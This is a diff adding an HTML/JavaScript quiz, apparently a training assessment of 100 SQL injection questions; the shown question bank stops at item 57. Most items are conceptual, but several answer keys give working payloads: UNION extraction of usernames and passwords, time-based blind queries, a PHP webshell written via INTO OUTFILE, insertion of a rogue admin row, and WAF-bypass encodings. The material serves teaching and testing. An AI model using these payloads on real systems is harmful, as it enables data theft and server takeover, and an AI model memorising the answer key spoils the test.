@@ -1,0 +1,1071 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SQL Injection Skills Test — 100 Marks</title>
+<style>
+:root {
+  --bg: #0d1117;
+  --bg2: #161b22;
+  --bg3: #21262d;
+  --border: #30363d;
+  --text: #c9d1d9;
+  --text2: #8b949e;
+  --accent: #58a6ff;
+  --green: #3fb950;
+  --red: #f85149;
+  --orange: #d2991d;
+  --purple: #a371f7;
+  --crit: #f85149;
+  --high: #d2991d;
+  --med: #a371f7;
+  --low: #3fb950;
+}
+* { box-sizing: border-box; margin: 0; padding: 0; }
+body { font-family: 'Segoe UI', system-ui, sans-serif; background: var(--bg); color: var(--text); display: flex; min-height: 100vh; }
+nav {
+  width: 260px; min-width: 260px; background: var(--bg2); border-right: 1px solid var(--border);
+  padding: 20px; position: sticky; top: 0; height: 100vh; overflow-y: auto;
+}
+nav h2 { font-size: 1.1em; color: var(--accent); margin-bottom: 16px; }
+nav a { display: block; color: var(--text2); text-decoration: none; padding: 6px 10px; border-radius: 6px; font-size: .88em; margin-bottom: 2px; transition: .15s; }
+nav a:hover, nav a.active { background: var(--bg3); color: var(--text); }
+nav .sep { border-top: 1px solid var(--border); margin: 12px 0; }
+nav .badge { float: right; background: var(--bg3); padding: 1px 7px; border-radius: 10px; font-size: .75em; }
+main { flex: 1; padding: 30px 40px; max-width: 900px; }
+header { margin-bottom: 30px; }
+header h1 { font-size: 1.6em; margin-bottom: 6px; }
+header p { color: var(--text2); font-size: .9em; }
+.section { margin-bottom: 40px; scroll-margin-top: 20px; }
+.section h2 { font-size: 1.25em; margin-bottom: 16px; padding-bottom: 8px; border-bottom: 1px solid var(--border); }
+.severity-grid { display: grid; grid-template-columns: repeat(4,1fr); gap: 12px; margin-bottom: 24px; }
+.sev-card { background: var(--bg2); border: 1px solid var(--border); border-radius: 8px; padding: 16px; text-align: center; }
+.sev-card .count { font-size: 2em; font-weight: 700; }
+.sev-card .label { font-size: .8em; color: var(--text2); margin-top: 4px; }
+.sev-card.crit { border-color: var(--crit); } .sev-card.crit .count { color: var(--crit); }
+.sev-card.high { border-color: var(--high); } .sev-card.high .count { color: var(--high); }
+.sev-card.med  { border-color: var(--med); }  .sev-card.med .count  { color: var(--med); }
+.sev-card.low  { border-color: var(--low); } .sev-card.low .count  { color: var(--low); }
+.diff-badge { display: inline-block; padding: 2px 10px; border-radius: 12px; font-size: .75em; font-weight: 600; margin-left: 8px; }
+.diff-easy { background: #1b3a1b; color: var(--green); }
+.diff-medium { background: #3a2e0e; color: var(--orange); }
+.diff-hard { background: #3a1111; color: var(--red); }
+.q-block { background: var(--bg2); border: 1px solid var(--border); border-radius: 10px; padding: 20px; margin-bottom: 16px; transition: .2s; }
+.q-block.correct { border-color: var(--green); background: #0d2818; }
+.q-block.wrong { border-color: var(--red); background: #280d0d; }
+.q-num { font-weight: 700; color: var(--accent); font-size: .85em; }
+.q-text { margin: 10px 0; line-height: 1.5; }
+.q-scenario { background: var(--bg3); border-left: 3px solid var(--orange); padding: 10px 14px; margin: 10px 0; border-radius: 0 6px 6px 0; font-family: 'Cascadia Code', 'Fira Code', monospace; font-size: .85em; white-space: pre-wrap; word-break: break-all; }
+.options { margin: 10px 0; }
+.option { display: block; padding: 9px 14px; margin: 4px 0; border: 1px solid var(--border); border-radius: 6px; cursor: pointer; transition: .15s; font-size: .93em; }
+.option:hover { background: var(--bg3); }
+.option input { margin-right: 10px; accent-color: var(--accent); }
+.query-input {
+  width: 100%; background: var(--bg); color: var(--text); border: 1px solid var(--border);
+  border-radius: 6px; padding: 12px; font-family: 'Cascadia Code', 'Fira Code', monospace;
+  font-size: .9em; resize: vertical; min-height: 50px; margin: 10px 0;
+}
+.query-input:focus { outline: none; border-color: var(--accent); }
+.btn {
+  background: var(--accent); color: #fff; border: none; padding: 10px 24px; border-radius: 6px;
+  cursor: pointer; font-size: .9em; font-weight: 600; margin-right: 8px; margin-bottom: 8px; transition: .15s;
+}
+.btn:hover { filter: brightness(1.15); }
+.btn-sec { background: var(--bg3); color: var(--text); border: 1px solid var(--border); }
+.answer-feedback { font-size: .85em; margin-top: 8px; padding: 8px 12px; border-radius: 6px; display: none; }
+.feedback-correct { background: #0d2818; color: var(--green); display: block; }
+.feedback-wrong { background: #280d0d; color: var(--red); display: block; }
+.score-bar {
+  background: var(--bg3); border-radius: 20px; height: 12px; margin: 10px 0 20px; overflow: hidden;
+}
+.score-fill { background: linear-gradient(90deg, var(--red), var(--orange), var(--green)); height: 100%; border-radius: 20px; transition: width .4s; }
+.toolbar { margin-bottom: 16px; }
+.progress { font-size: .85em; color: var(--text2); text-align: center; margin-top: 6px; }
+.category-header { background: var(--bg3); border-radius: 8px; padding: 12px 18px; margin-bottom: 16px; display: flex; justify-content: space-between; align-items: center; }
+.cat-name { font-weight: 600; }
+.cat-stats { font-size: .85em; color: var(--text2); }
+footer { margin-top: 40px; padding-top: 20px; border-top: 1px solid var(--border); color: var(--text2); font-size: .8em; text-align: center; }
+@media (max-width: 800px) { nav { display: none; } main { padding: 16px; } }
+</style>
+</head>
+<body>
+
+<nav>
+  <h2>SQLi Test</h2>
+  <a href="#top">Top</a>
+  <a href="#score-section">Score Summary</a>
+  <div class="sep"></div>
+  <a href="#cat-general-sqli">General SQLi<span class="badge">Q1–25</span></a>
+  <a href="#cat-select-read-injection">SELECT / Read<span class="badge">Q26–45</span></a>
+  <a href="#cat-insert-injection">INSERT Injection<span class="badge">Q46–60</span></a>
+  <a href="#cat-update-injection">UPDATE Injection<span class="badge">Q61–75</span></a>
+  <a href="#cat-delete-injection">DELETE Injection<span class="badge">Q76–90</span></a>
+  <a href="#cat-advanced-hard">Advanced / Hard<span class="badge">Q91–100</span></a>
+  <div class="sep"></div>
+  <a href="javascript:scrollTo(0,0)">&#8593; Back to top</a>
+</nav>
+
+<main>
+
+<header id="top">
+  <h1>SQL Injection Skills Assessment</h1>
+  <p>100 Questions &bull; 100 Marks &bull; 6 Categories &bull; Easy / Medium / Hard</p>
+</header>
+
+<section id="score-section" class="section">
+  <h2>Score Summary</h2>
+  <div class="severity-grid">
+    <div class="sev-card low"><div class="count" id="score-total">0</div><div class="label">Total / 100</div></div>
+    <div class="sev-card crit"><div class="count" id="score-wrong">0</div><div class="label">Incorrect</div></div>
+    <div class="sev-card high"><div class="count" id="score-skipped">100</div><div class="label">Unanswered</div></div>
+    <div class="sev-card med"><div class="count" id="score-pct">0%</div><div class="label">Percentage</div></div>
+  </div>
+  <div class="score-bar"><div class="score-fill" id="score-fill" style="width:0%"></div></div>
+  <div class="progress" id="progress-text">0 of 100 answered</div>
+  <div class="toolbar">
+    <button class="btn" onclick="gradeAll()">Submit All &amp; Grade</button>
+    <button class="btn btn-sec" onclick="resetAll()">Reset Test</button>
+    <button class="btn btn-sec" onclick="window.print()">Print</button>
+  </div>
+</section>
+
+<div id="questions-container"></div>
+
+<div class="toolbar" style="text-align:center;margin:30px 0;">
+  <button class="btn" onclick="gradeAll()" style="font-size:1.1em;padding:14px 40px;">Submit All &amp; Grade</button>
+  <button class="btn btn-sec" onclick="resetAll()" style="font-size:1em;padding:12px 24px;">Reset Test</button>
+</div>
+
+<footer>
+  SQL Injection Skills Test &bull; 100 Questions &bull; Generated for training purposes
+</footer>
+
+</main>
+
+<script>
+// ===== QUESTION BANK =====
+const Q = [
+  {id:1,cat:"General SQLi",diff:"easy",type:"mcq",
+   q:"What does SQLi stand for?",
+   opts:["Structured Query Language Injection","Simple Query Link Injection","Sequential Query Language Interface","Standard Query Logic Injection"],
+   ans:0,
+   exp:"SQLi = Structured Query Language Injection — injecting malicious SQL code into application queries."
+  },
+
+  {id:2,cat:"General SQLi",diff:"easy",type:"mcq",
+   q:"Which symbol is commonly used to comment out the rest of a SQL query in MySQL?",
+   opts:["// (double slash)","-- (double dash with space)","# (hash)","Both -- and #"],
+   ans:3,
+   exp:"MySQL supports both -- (with a trailing space) and # for single-line comments. -- without a space is not recognized."
+  },
+
+  {id:3,cat:"General SQLi",diff:"easy",type:"mcq",
+   q:"What is an in-band SQL injection?",
+   opts:["Results shown directly in the application response","Results sent via email","Results written to a file","No results are visible"],
+   ans:0,
+   exp:"In-band SQLi displays query results directly in the HTTP response — the easiest to exploit."
+  },
+
+  {id:4,cat:"General SQLi",diff:"easy",type:"mcq",
+   q:"Which HTTP method is NOT commonly vulnerable to SQL injection?",
+   opts:["GET","POST","Cookie","None — all can be vulnerable"],
+   ans:3,
+   exp:"Any user-supplied input that reaches a SQL query can be vulnerable: GET params, POST body, Cookies, HTTP headers, etc."
+  },
+
+  {id:5,cat:"General SQLi",diff:"easy",type:"mcq",
+   q:"What does <code>' OR '1'='1</code> achieve in a login bypass?",
+   opts:["Always evaluates to TRUE","Always evaluates to FALSE","Causes a syntax error","Deletes the users table"],
+   ans:0,
+   exp:"OR '1'='1' makes the WHERE clause always TRUE, bypassing login checks and returning the first user in the table."
+  },
+
+  {id:6,cat:"General SQLi",diff:"easy",type:"mcq",
+   q:"What does the UNION operator do in SQL?",
+   opts:["Deletes duplicate rows","Combines result sets of multiple SELECT statements","Updates multiple tables","Creates table joins"],
+   ans:1,
+   exp:"UNION combines the result sets of two or more SELECT statements into a single result set."
+  },
+
+  {id:7,cat:"General SQLi",diff:"easy",type:"mcq",
+   q:"In MySQL, which function returns the database version?",
+   opts:["@@version","db_version()","version()","get_version()"],
+   ans:2,
+   exp:"MySQL's version() function returns the current database version string (e.g., 8.0.35)."
+  },
+
+  {id:8,cat:"General SQLi",diff:"easy",type:"mcq",
+   q:"What is the purpose of ORDER BY in a SQL injection context?",
+   opts:["Sorting results alphabetically","Determining the number of columns in a query","Filtering duplicate rows","Grouping aggregated data"],
+   ans:1,
+   exp:"ORDER BY N tests how many columns exist — if N exceeds the column count, an error is thrown. Used to enumerate columns for UNION."
+  },
+
+  {id:9,cat:"General SQLi",diff:"easy",type:"mcq",
+   q:"Which character terminates a SQL statement?",
+   opts:[": (colon)",", (comma)","; (semicolon)","| (pipe)"],
+   ans:2,
+   exp:"The semicolon (;) terminates a SQL statement, enabling stacked queries when supported by the DB driver."
+  },
+
+  {id:10,cat:"General SQLi",diff:"easy",type:"mcq",
+   q:"What is the purpose of a 'true' condition like <code>OR 1=1</code> in a WHERE clause?",
+   opts:["To make the WHERE clause always true and return all rows","To delete all data","To cause a division by zero","To encrypt the output"],
+   ans:0,
+   exp:"OR 1=1 forces the WHERE condition to evaluate to true for every row, returning the entire table."
+  },
+
+  {id:11,cat:"General SQLi",diff:"medium",type:"mcq",
+   q:"What is Second-Order SQL Injection?",
+   opts:["Injection that executes twice in one request","Payload stored now, executed later when retrieved unsafely","Injection using two different parameters","Injection affecting exactly two tables"],
+   ans:1,
+   exp:"Second-order SQLi stores a payload now (e.g., in a username) that executes later when the stored value is used unsafely in another query."
+  },
+
+  {id:12,cat:"General SQLi",diff:"medium",type:"mcq",
+   q:"Which SQL injection type relies on TRUE/FALSE response analysis?",
+   opts:["Error-based","Union-based","Boolean-based blind","Stacked queries"],
+   ans:2,
+   exp:"Boolean-based blind SQLi sends conditional queries and observes TRUE/FALSE differences in responses (content length, status code, etc.)."
+  },
+
+  {id:13,cat:"General SQLi",diff:"medium",type:"mcq",
+   q:"What does INFORMATION_SCHEMA contain?",
+   opts:["User passwords","Database metadata (tables, columns, schemas)","Application error logs","Stored procedure source code only"],
+   ans:1,
+   exp:"INFORMATION_SCHEMA is a meta-database containing schema, table, and column metadata for all user databases."
+  },
+
+  {id:14,cat:"General SQLi",diff:"medium",type:"mcq",
+   q:"In PostgreSQL, which operator concatenates strings?",
+   opts:["+ (plus)","& (ampersand)","|| (double pipe)","CONCAT() function only"],
+   ans:2,
+   exp:"PostgreSQL uses || for string concatenation. MySQL uses CONCAT(), MSSQL uses +."
+  },
+
+  {id:15,cat:"General SQLi",diff:"medium",type:"mcq",
+   q:"Which technique can bypass WAFs that block spaces in SQLi payloads?",
+   opts:["Using /**/ comments","Using + or %20","Using tab/newline characters","All of the above"],
+   ans:3,
+   exp:"/**/ comments, URL-encoding (+ or %20), and tabs/newlines all replace spaces — useful for WAF bypass."
+  },
+
+  {id:16,cat:"General SQLi",diff:"medium",type:"mcq",
+   q:"What is Out-of-Band (OOB) SQL Injection?",
+   opts:["Injection within the same HTTP request","Exfiltrating data via alternative channels (DNS, HTTP)","Injection via WebSockets","Using out-of-band error messages"],
+   ans:1,
+   exp:"OOB SQLi exfiltrates data via alternative channels (DNS lookups, HTTP requests) instead of the direct response."
+  },
+
+  {id:17,cat:"General SQLi",diff:"medium",type:"mcq",
+   q:"In Microsoft SQL Server, what does xp_cmdshell allow?",
+   opts:["Listing database files","Executing OS commands on the server","Creating new user accounts","Dropping stored procedures"],
+   ans:1,
+   exp:"xp_cmdshell is an extended stored procedure in MSSQL that executes OS commands with the SQL Server service account privileges."
+  },
+
+  {id:18,cat:"General SQLi",diff:"medium",type:"mcq",
+   q:"What type of SQLi uses SLEEP() or WAITFOR DELAY?",
+   opts:["Error-based","Union-based","Time-based blind","Stacked queries"],
+   ans:2,
+   exp:"Time-based blind SQLi uses SLEEP() in MySQL or WAITFOR DELAY in MSSQL to introduce delays based on conditions, extracting data bit by bit."
+  },
+
+  {id:19,cat:"General SQLi",diff:"medium",type:"mcq",
+   q:"Which MySQL function reads files from the server filesystem?",
+   opts:["read_file()","LOAD_FILE()","file_get_contents()","fopen()"],
+   ans:1,
+   exp:"LOAD_FILE() reads the contents of a file on the MySQL server filesystem — requires FILE privilege and the file must be readable by the MySQL user."
+  },
+
+  {id:20,cat:"General SQLi",diff:"medium",type:"mcq",
+   q:"What does 'Error-based SQL injection' exploit?",
+   opts:["User login errors","Database error messages that leak data","HTTP 500 errors","Network timeout errors"],
+   ans:1,
+   exp:"Error-based SQLi triggers database errors that include sensitive data in the error message shown to the user."
+  },
+
+  {id:21,cat:"General SQLi",diff:"hard",type:"mcq",
+   q:"In Oracle SQL, which dummy table is used when no real table is needed?",
+   opts:["mysql","dual","sys","dummy"],
+   ans:1,
+   exp:"Oracle requires a FROM clause; the DUAL table is a dummy single-row table for queries that don't need a real table."
+  },
+
+  {id:22,cat:"General SQLi",diff:"hard",type:"mcq",
+   q:"What is the difference between stacked queries and UNION injection?",
+   opts:["No difference","Stacked = multiple independent statements; UNION = combines SELECT results","UNION executes multiple statements","Stacked queries only work in PostgreSQL"],
+   ans:1,
+   exp:"Stacked queries use ; to execute multiple independent statements. UNION combines results within a single SELECT. Stacked queries require multi-statement support."
+  },
+
+  {id:23,cat:"General SQLi",diff:"hard",type:"mcq",
+   q:"Which encoding bypass technique sends %2527 for a single quote?",
+   opts:["URL encoding","Double URL encoding","Base64 encoding","Hex encoding"],
+   ans:1,
+   exp:"%2527 is double URL encoding — the %25 decodes to %, leaving %27 which decodes to a single quote, bypassing single-decode WAFs."
+  },
+
+  {id:24,cat:"General SQLi",diff:"hard",type:"mcq",
+   q:"What does the NULL byte (%00) sometimes achieve in SQLi?",
+   opts:["Adds a null character to output","Terminates string processing early in vulnerable backends","Comments out the rest of the query","Triggers NULL comparison"],
+   ans:1,
+   exp:"In languages like C and PHP, NULL byte (%00) can terminate string processing early, truncating the query at the injection point."
+  },
+
+  {id:25,cat:"General SQLi",diff:"hard",type:"mcq",
+   q:"Which SQLi type requires the application to have multiple SQL statements enabled?",
+   opts:["Union-based","Error-based","Stacked queries","Boolean-based blind"],
+   ans:2,
+   exp:"Stacked queries require the DB driver/library to support multiple statements (e.g., mysqli_multi_query). Not all connectors enable this."
+  },
+
+  {id:26,cat:"SELECT / Read Injection",diff:"easy",type:"mcq",
+   q:"Which clause must match column count between queries in a UNION injection?",
+   opts:["WHERE","FROM","SELECT","ORDER BY"],
+   ans:2,
+   exp:"UNION SELECT requires the same number of columns in both SELECT statements for the query to be valid."
+  },
+
+  {id:27,cat:"SELECT / Read Injection",diff:"easy",type:"mcq",
+   q:"In MySQL, how do you list all tables in the current database?",
+   opts:["SHOW TABLES","SELECT table_name FROM information_schema.tables WHERE table_schema=database()","LIST TABLES","Both A and B"],
+   ans:3,
+   exp:"Both SHOW TABLES and querying information_schema.tables with table_schema=database() list all tables in the current database."
+  },
+
+  {id:28,cat:"SELECT / Read Injection",diff:"easy",type:"mcq",
+   q:"What does <code>UNION SELECT 1,2,3--</code> help identify?",
+   opts:["Database version","Number of columns and which are reflected in output","Table names","User passwords"],
+   ans:1,
+   exp:"UNION SELECT 1,2,3,... helps determine column count (by trial and error) and which column positions produce visible output on the page."
+  },
+
+  {id:29,cat:"SELECT / Read Injection",diff:"easy",type:"mcq",
+   q:"How do you retrieve column names in MySQL via SQLi?",
+   opts:["SELECT column_name FROM information_schema.columns WHERE table_name='users'","DESCRIBE users","SHOW COLUMNS FROM users","All of the above"],
+   ans:3,
+   exp:"All three methods retrieve column names from MySQL — information_schema.columns is most common in SQLi, DESCRIBE/SHOW are shorter alternatives."
+  },
+
+  {id:30,cat:"SELECT / Read Injection",diff:"easy",type:"mcq",
+   q:"What does <code>GROUP_CONCAT()</code> do in MySQL?",
+   opts:["Groups rows by column","Concatenates multiple row values into a single string","Counts group members","Creates table groups"],
+   ans:1,
+   exp:"GROUP_CONCAT() concatenates values from multiple rows into a single string, essential for extracting full table contents via a single UNION injection."
+  },
+
+  {id:31,cat:"SELECT / Read Injection",diff:"medium",type:"mcq",
+   q:"You find a page <code>/product.php?id=5</code>. Which payload tests for numeric SQLi?",
+   opts:["5'","5 AND 1=1","5' OR '1'='1","5\" OR \"1\"=\"1"],
+   ans:1,
+   exp:"For numeric injection, no quote is needed. 5 AND 1=1 tests if the parameter is interpolated as a number in the SQL query."
+  },
+
+  {id:32,cat:"SELECT / Read Injection",diff:"medium",type:"mcq",
+   q:"In a UNION injection with 4 columns, column 2 reflects on page. How do you extract the database name?",
+   opts:["UNION SELECT database(),2,3,4--","UNION SELECT 1,database(),3,4--","UNION SELECT 1,2,3,database()--","UNION SELECT 1,2,database(),4--"],
+   ans:1,
+   exp:"Since column 2 reflects output, place database() in position 2 of the UNION SELECT to see the database name on the page."
+  },
+
+  {id:33,cat:"SELECT / Read Injection",diff:"medium",type:"mcq",
+   q:"What does <code>LIMIT 0,1</code> achieve in a UNION SQLi?",
+   opts:["Limits results to first row only","Skips the first row","Limits to 0 results","Returns last row"],
+   ans:0,
+   exp:"LIMIT 0,1 returns only the first row (offset 0, count 1). Used to extract one row at a time when only single-row output is displayed."
+  },
+
+  {id:34,cat:"SELECT / Read Injection",diff:"medium",type:"mcq",
+   q:"Which payload extracts table names from MySQL when column 1 reflects?",
+   opts:["UNION SELECT 1,table_name FROM information_schema.tables--","UNION SELECT table_name,2 FROM information_schema.tables--","UNION SELECT 1,table_name,3 FROM information_schema.tables--","Any of the above depending on column count"],
+   ans:3,
+   exp:"Any UNION SELECT that places table_name in a reflected column position and has the correct column count will work."
+  },
+
+  {id:35,cat:"SELECT / Read Injection",diff:"medium",type:"mcq",
+   q:"In MSSQL, how do you concatenate multiple rows into one string?",
+   opts:["GROUP_CONCAT()","STRING_AGG()","LISTAGG()","CONCAT_WS()"],
+   ans:1,
+   exp:"STRING_AGG() is MSSQL's row concatenation function (SQL Server 2017+). MySQL uses GROUP_CONCAT(), Oracle uses LISTAGG()."
+  },
+
+  {id:36,cat:"SELECT / Read Injection",diff:"medium",type:"query",
+   q:"Write a UNION injection payload to extract the database name from a 3-column query where column 2 is reflected on the page. The vulnerable parameter is <code>?id=</code> with a numeric value.",
+   scenario:"URL: https://target.com/product.php?id=1\nInjection point: numeric id parameter\nColumns: 3\nReflected column: 2nd\nDBMS: MySQL",
+   ans:undefined,
+   exp:"Numeric injection: 1 UNION SELECT 1,database(),3-- places database() in column 2 which reflects on the page.",
+   ansPat:["union","select","1","database()","2","3","--"],
+   expected:"1 UNION SELECT 1,database(),3-- or similar"
+  },
+
+  {id:37,cat:"SELECT / Read Injection",diff:"medium",type:"query",
+   q:"Write a UNION payload to list all table names from a MySQL database with 4 columns where column 3 reflects output.",
+   scenario:"Columns: 4 | Reflected column: 3rd | DBMS: MySQL | Injection point: numeric",
+   ans:undefined,
+   exp:"UNION SELECT 1,2,table_name,4 FROM information_schema.tables WHERE table_schema=database()-- places table names in the reflected column 3.",
+   ansPat:["union","select","table_name","information_schema","--"],
+   expected:"UNION SELECT 1,2,table_name,4 FROM information_schema.tables WHERE table_schema=database()--"
+  },
+
+  {id:38,cat:"SELECT / Read Injection",diff:"hard",type:"query",
+   q:"Write a payload to extract username and password columns from a 'users' table in a MySQL DB. 5 columns, columns 2 and 4 reflect. Use GROUP_CONCAT to combine rows.",
+   scenario:"Columns: 5 | Reflected columns: 2, 4 | Table: users | Columns to extract: username, password | DBMS: MySQL",
+   ans:undefined,
+   exp:"GROUP_CONCAT concatenates all username rows (col 2) and all password rows (col 4) for display in one result row.",
+   ansPat:["union","select","group_concat","username","password","users","--"],
+   expected:"UNION SELECT 1,GROUP_CONCAT(username),3,GROUP_CONCAT(password),5 FROM users--"
+  },
+
+  {id:39,cat:"SELECT / Read Injection",diff:"hard",type:"query",
+   q:"Write a time-based blind SQLi payload for MySQL that checks if the first character of the database name is 's'. Use SLEEP(5).",
+   scenario:"Blind injection — no visible output. Boolean/time-based extraction needed. DBMS: MySQL.",
+   ans:undefined,
+   exp:"IF(SUBSTRING(database(),1,1)='s',SLEEP(5),0) — if the first char of database() is 's', sleep 5 seconds, otherwise 0. Used for blind extraction.",
+   ansPat:["if","substring","database()","sleep","--"],
+   expected:"' AND IF(SUBSTRING(database(),1,1)='s',SLEEP(5),0)--"
+  },
+
+  {id:40,cat:"SELECT / Read Injection",diff:"hard",type:"query",
+   q:"Write a payload using <code>INTO OUTFILE</code> to write a PHP webshell to the webroot via MySQL SQLi.",
+   scenario:"MySQL with FILE privilege. Webroot at /var/www/html/. Need to write a simple PHP shell.",
+   ans:undefined,
+   exp:"INTO OUTFILE writes query results to a file. Requires FILE privilege and writable directory. Used for webshell deployment.",
+   ansPat:["union","select","into","outfile","<?php","system","--"],
+   expected:"UNION SELECT '<?php system($_GET[\\'cmd\\']); ?>' INTO OUTFILE '/var/www/html/shell.php'--"
+  },
+
+  {id:41,cat:"SELECT / Read Injection",diff:"easy",type:"mcq",
+   q:"What does the SQL query <code>SELECT * FROM users WHERE id='1' UNION SELECT 1,2,3--'</code> return?",
+   opts:["Only the row with id=1","Row id=1 plus a row with values 1,2,3","Only values 1,2,3","A syntax error"],
+   ans:1,
+   exp:"The UNION adds a second row with values 1,2,3 to the result set — assuming the users table has exactly 3 columns."
+  },
+
+  {id:42,cat:"SELECT / Read Injection",diff:"medium",type:"mcq",
+   q:"Which function converts a hex string back to readable text in MySQL?",
+   opts:["hex()","unhex()","0x...","CAST()"],
+   ans:1,
+   exp:"UNHEX() converts a hex string to its binary/string representation. Useful for encoding payloads to bypass filters."
+  },
+
+  {id:43,cat:"SELECT / Read Injection",diff:"medium",type:"mcq",
+   q:"What is the purpose of <code>ORDER BY 100--</code> in SQLi column counting?",
+   opts:["Sort by 100th row","Test if 100 columns exist — error means fewer","Select exactly 100 rows","Group by 100 columns"],
+   ans:1,
+   exp:"ORDER BY N triggers an error when N exceeds the number of columns, revealing the exact column count for UNION attacks."
+  },
+
+  {id:44,cat:"SELECT / Read Injection",diff:"hard",type:"mcq",
+   q:"In a PostgreSQL SQLi, how do you retrieve the current database name?",
+   opts:["SELECT database()","SELECT current_database()","SELECT db_name()","SELECT @@database"],
+   ans:1,
+   exp:"PostgreSQL uses current_database() to return the current database name. database() is MySQL-specific."
+  },
+
+  {id:45,cat:"SELECT / Read Injection",diff:"hard",type:"mcq",
+   q:"What technique extracts data character-by-character using conditional delays?",
+   opts:["Union-based extraction","Error-based extraction","Time-based blind extraction","Stacked query extraction"],
+   ans:2,
+   exp:"Time-based blind extraction iterates character-by-character, using conditional delays to determine each character value."
+  },
+
+  {id:46,cat:"INSERT Injection",diff:"easy",type:"mcq",
+   q:"Which SQL statement is used to add new rows to a table?",
+   opts:["ADD","INSERT","CREATE","APPEND"],
+   ans:1,
+   exp:"INSERT adds new rows to a table. UPDATE modifies existing rows. DELETE removes rows."
+  },
+
+  {id:47,cat:"INSERT Injection",diff:"easy",type:"mcq",
+   q:"In <code>INSERT INTO users (name) VALUES ('input')</code>, which payload closes the string and adds a subquery?",
+   opts:["' OR 1=1--","'); DELETE FROM users;--","')--","'+(SELECT user())--"],
+   ans:2,
+   exp:"')-- closes the string and parenthesis, then comments out the rest. Can be followed by a subquery or additional VALUES."
+  },
+
+  {id:48,cat:"INSERT Injection",diff:"medium",type:"mcq",
+   q:"What type of attack does <code>INSERT INTO users VALUES ('attacker','attacker@evil.com')</code> represent?",
+   opts:["Blind SQLi","Second-order SQLi if the email value is later used unsafely","Error-based SQLi","Time-based SQLi"],
+   ans:1,
+   exp:"If the stored email value is later used unsafely in a SELECT/UPDATE/DELETE query, the injection triggers then — classic second-order SQLi."
+  },
+
+  {id:49,cat:"INSERT Injection",diff:"medium",type:"mcq",
+   q:"In a registration form with fields (username, email, password), which field is most likely vulnerable to second-order SQLi?",
+   opts:["Username (displayed on profiles)","Email (sent via SMTP)","Password (hashed immediately)","All are equally likely"],
+   ans:0,
+   exp:"The username is most likely to be displayed on profile pages, comment sections, or user lists — making it a prime second-order target."
+  },
+
+  {id:50,cat:"INSERT Injection",diff:"medium",type:"mcq",
+   q:"Which payload extracts data via error-based INSERT injection in MySQL using EXTRACTVALUE?",
+   opts:["' AND EXTRACTVALUE(1,CONCAT(0x7e,database()))--","EXTRACTVALUE is for XML only","' OR EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database())))--","' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database()))) AND '1'='1"],
+   ans:3,
+   exp:"EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database()))) triggers an XPATH error containing the database name. Must balance quotes with AND '1'='1."
+  },
+
+  {id:51,cat:"INSERT Injection",diff:"medium",type:"query",
+   q:"A signup form runs: <code>INSERT INTO users (username, pass) VALUES ('$u', '$p')</code>. Craft a payload for the username field that will also insert a second admin user.",
+   scenario:"INSERT statement: INSERT INTO users (username, pass) VALUES ('input1', 'input2')\nGoal: Insert an extra row with username='admin' and pass='hacked'\nDBMS: MySQL (supports stacked queries? Assume yes for this exercise)",
+   ans:undefined,
+   exp:"Closing the VALUES with '),(' then adding a new row inserts both the original registration and the malicious admin row. Stacked query variant also valid.",
+   ansPat:["insert","admin","hacked",")","--"],
+   expected:"test'),('admin','hacked')-- or test'); INSERT INTO users VALUES('admin','hacked');--"
+  },
+
+  {id:52,cat:"INSERT Injection",diff:"hard",type:"query",
+   q:"An INSERT statement: <code>INSERT INTO posts (title, body) VALUES ('$title', '$body')</code>. Extract the database version via error-based technique in the title field. MySQL.",
+   scenario:"Error-based INSERT injection. Use EXTRACTVALUE or UPDATEXML.\nDBMS: MySQL\nReflected: The error message is shown on screen.",
+   ans:undefined,
+   exp:"EXTRACTVALUE(1,CONCAT(0x7e,version())) triggers an error containing the MySQL version. The AND '1'='1 balances the trailing quote.",
+   ansPat:["extractvalue","updatexml","concat","0x7e","version","--"],
+   expected:"' AND EXTRACTVALUE(1,CONCAT(0x7e,version())) AND '1'='1"
+  },
+
+  {id:53,cat:"INSERT Injection",diff:"hard",type:"query",
+   q:"In an INSERT statement with 4 columns: <code>INSERT INTO logs (user,action,ip,timestamp) VALUES ('$u','$a','$ip',NOW())</code>. You control the <code>user</code> parameter. Extract the database name using a subquery.",
+   scenario:"4 columns INSERT. You control first parameter only (user field). Must use subquery in VALUES to leak data into the inserted row.\nDBMS: MySQL",
+   ans:undefined,
+   exp:"Using a subquery in VALUES: '),((SELECT database()),'a','b',NOW())-- replaces subsequent column values with a subquery result.",
+   ansPat:[")","select","database()","--"],
+   expected:"'),((SELECT database()),'a','b',NOW())-- or '+(SELECT database())+','a','127.0.0.1',NOW())--"
+  },
+
+  {id:54,cat:"INSERT Injection",diff:"medium",type:"mcq",
+   q:"What does the payload <code>'),((SELECT group_concat(table_name) FROM information_schema.tables WHERE table_schema=database()),'x','y',NOW())--</code> do in an INSERT injection?",
+   opts:["Deletes all tables","Inserts all table names into the current row being inserted","Drops the database","Creates a backup"],
+   ans:1,
+   exp:"The subquery returns all table names via GROUP_CONCAT, and the result is inserted as one of the column values in the new row."
+  },
+
+  {id:55,cat:"INSERT Injection",diff:"medium",type:"mcq",
+   q:"Which of these is a valid technique for INSERT injection when stacked queries are disabled?",
+   opts:["Use subqueries in VALUES","Use error-based functions like EXTRACTVALUE","Use time-based delays with IF conditions","All of the above"],
+   ans:3,
+   exp:"When stacked queries are disabled, subqueries, error-based techniques, and time-based delays are all valid extraction methods."
+  },
+
+  {id:56,cat:"INSERT Injection",diff:"hard",type:"query",
+   q:"You have an INSERT injection in a contact form: <code>INSERT INTO messages (name,email,msg) VALUES ('$n','$e','$m')</code>. Extract the MySQL version string using a subquery in the name field.",
+   scenario:"3 columns. Only name field is injectable. Output of the INSERT is not visible — you must use error-based or make the version appear somewhere.\nAssume error messages are shown.",
+   ans:undefined,
+   exp:"EXTRACTVALUE(1,CONCAT(0x7e,version())) in an INSERT triggers an XPATH error displaying the version. AND '1'='1 balances the trailing quote.",
+   ansPat:["extractvalue","updatexml","version()","concat","0x7e","--"],
+   expected:"' AND EXTRACTVALUE(1,CONCAT(0x7e,version())) AND '1'='1"
+  },
+
+  {id:57,cat:"INSERT Injection",diff:"medium",type:"mcq",
+   q:"What is the safest way for an application to prevent INSERT SQL injection?",
+   opts:["Escape single quotes","Use htmlspecialchars()","Use parameterized queries / prepared statements","Validate input length"],
+   ans:2,
